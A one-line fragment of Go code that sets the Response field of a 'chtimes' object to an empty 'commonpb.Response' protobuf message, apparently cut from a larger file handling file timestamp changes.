 	chtimes.Response = &commonpb.Response{}
